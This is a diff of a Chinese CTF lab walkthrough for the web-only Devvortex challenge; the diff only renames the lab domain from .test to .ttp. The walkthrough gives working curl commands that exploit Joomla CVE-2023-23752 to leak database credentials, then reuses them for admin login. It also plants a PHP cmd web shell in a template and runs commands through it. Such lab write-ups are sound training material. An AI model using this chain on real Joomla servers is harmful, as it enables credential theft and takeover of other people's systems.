@@ -5,7 +5,7 @@
 
 ## 攻击路径与范围
 
-本题复现 Devvortex 的 Web 初始访问路径：公开网站 `devvortex.test` → HTTP Host 枚举发现 `dev.devvortex.test` → Joomla 4.2.6 → CVE-2023-23752 未授权配置泄露 → 数据库凭据复用登录 Joomla Super User → Cassiopeia 模板编辑器写入 PHP → PHP-FPM 以 `www-data` 身份执行 → 读取 Web Flag。
+本题复现 Devvortex 的 Web 初始访问路径：公开网站 `devvortex.ttp` → HTTP Host 枚举发现 `dev.devvortex.ttp` → Joomla 4.2.6 → CVE-2023-23752 未授权配置泄露 → 数据库凭据复用登录 Joomla Super User → Cassiopeia 模板编辑器写入 PHP → PHP-FPM 以 `www-data` 身份执行 → 读取 Web Flag。
 
 本平台版本限定为 Web-only，只包含一个 Web Flag，不包含原始 Linux 机器后续的 SSH 凭据复用、用户切换、Apport 或 Root Flag。
 
@@ -15,28 +15,28 @@
 
 ```bash
 $ curl -sS http://<TARGET>/contact.html | grep -Eo '[[:alnum:]._%+-]+@[[:alnum:].-]+'
-hello@devvortex.test
+hello@devvortex.ttp
 ```
 
 联系邮箱给出了公司使用的基础域名。先在攻击沙箱中将公开站点映射到目标 IP，并验证解析结果：
 
 ~~~bash
-$ printf '%s %s\n' '<TARGET_IP>' 'devvortex.test' | sudo tee -a /etc/hosts
-<TARGET_IP> devvortex.test
-$ getent hosts devvortex.test
-<TARGET_IP> devvortex.test
+$ printf '%s %s\n' '<TARGET_IP>' 'devvortex.ttp' | sudo tee -a /etc/hosts
+<TARGET_IP> devvortex.ttp
+$ getent hosts devvortex.ttp
+<TARGET_IP> devvortex.ttp
 ~~~
 
 hosts 文件只负责名称解析。Nginx 可以让多个站点共用同一个 IP 和 TCP 端口，再根据 HTTP 请求中的 `Host` 请求头选择对应的虚拟主机。因此，发现隐藏站点时不需要预先把它写入 hosts 文件；枚举器只需对同一个目标发送不同的 Host 值。
 
 ```bash
-$ ffuf -ac -w /usr/share/seclists/Discovery/DNS/subdomains-top1million-5000.txt -u http://devvortex.test/ -H 'Host: FUZZ.devvortex.test'
+$ ffuf -ac -w /usr/share/seclists/Discovery/DNS/subdomains-top1million-5000.txt -u http://devvortex.ttp/ -H 'Host: fuzz.devvortex.ttp'
 ```
 
 发现不同响应后，使用目标 IP 和 Host 头确认：
 
 ```bash
-$ curl -i -H 'Host: dev.devvortex.test' http://<TARGET>/
+$ curl -i -H 'Host: dev.devvortex.ttp' http://<TARGET>/
 ```
 
 该虚拟主机返回 Joomla 站点。这里的 `dev` 是一个普通子域名标签；一个有意义的子域名足以表达开发环境，不需要额外叠加多级域名。
@@ -46,7 +46,7 @@ $ curl -i -H 'Host: dev.devvortex.test' http://<TARGET>/
 检查 Joomla 对外提供的版本清单：
 
 ```bash
-$ curl -sS -H 'Host: dev.devvortex.test' http://<TARGET>/administrator/manifests/files/joomla.xml
+$ curl -sS -H 'Host: dev.devvortex.ttp' http://<TARGET>/administrator/manifests/files/joomla.xml
 ```
 
 响应中的版本为 **4.2.6**。Joomla 官方公告将 4.0.0 至 4.2.7 列为 CVE-2023-23752 的受影响版本，修复版本为 4.2.8。参见 [Joomla 官方安全公告](https://developer.joomla.org/security-centre/894-20230201-core-improper-access-check-in-webservice-endpoints.html)。
@@ -56,7 +56,7 @@ $ curl -sS -H 'Host: dev.devvortex.test' http://<TARGET>/administrator/manifests
 Joomla 4 提供 Web Services API。检查应用配置端点：
 
 ```bash
-$ curl -sS -H 'Host: dev.devvortex.test' -H 'Accept: application/vnd.api+json' 'http://<TARGET>/api/index.php/v1/config/application?public=true' | jq -r '.. | objects | to_entries[]? | select(.key == "user" or .key == "password" or .key == "db" or .key == "host") | "\(.key)=\(.value)"'
+$ curl -sS -H 'Host: dev.devvortex.ttp' -H 'Accept: application/vnd.api+json' 'http://<TARGET>/api/index.php/v1/config/application?public=true' | jq -r '.. | objects | to_entries[]? | select(.key == "user" or .key == "password" or .key == "db" or .key == "host") | "\(.key)=\(.value)"'
 ```
 
 `Accept: application/vnd.api+json` 声明客户端希望接收 JSON:API 格式的响应，是内容协商要求，不是访问控制参数。漏洞的关键是 `public=true` 如何影响 Joomla API Router 的访问判断。
@@ -119,7 +119,7 @@ if (array_key_exists('public', $query)) {
 访问 Joomla 管理入口：
 
 ```text
-http://dev.devvortex.test/administrator/
+http://dev.devvortex.ttp/administrator/
 ```
 
 使用用户名 `lewis` 和上一步泄露的密码登录。配置泄露由此转化为后台账户访问：并不是数据库用户名天然等于 Joomla 用户名，而是这台应用实际复用了同一组凭据。
@@ -145,7 +145,7 @@ if (isset($_GET['cmd'])) {
 保存后，通过 HTTP 验证执行身份：
 
 ```bash
-$ curl -sS -H 'Host: dev.devvortex.test' 'http://<TARGET>/templates/cassiopeia/error.php?cmd=id%20-un'
+$ curl -sS -H 'Host: dev.devvortex.ttp' 'http://<TARGET>/templates/cassiopeia/error.php?cmd=id%20-un'
 ```
 
 预期输出：
@@ -157,7 +157,7 @@ www-data
 这说明 PHP 代码由 Web 服务执行，当前系统身份为 `www-data`。随后读取 Web Flag：
 
 ```bash
-$ curl -sS -H 'Host: dev.devvortex.test' 'http://<TARGET>/templates/cassiopeia/error.php?cmd=cat%20/home/www-data/user.txt'
+$ curl -sS -H 'Host: dev.devvortex.ttp' 'http://<TARGET>/templates/cassiopeia/error.php?cmd=cat%20/home/www-data/user.txt'
 ```
 
 提交返回的 `TTP{...}` Flag 即可完成本题。
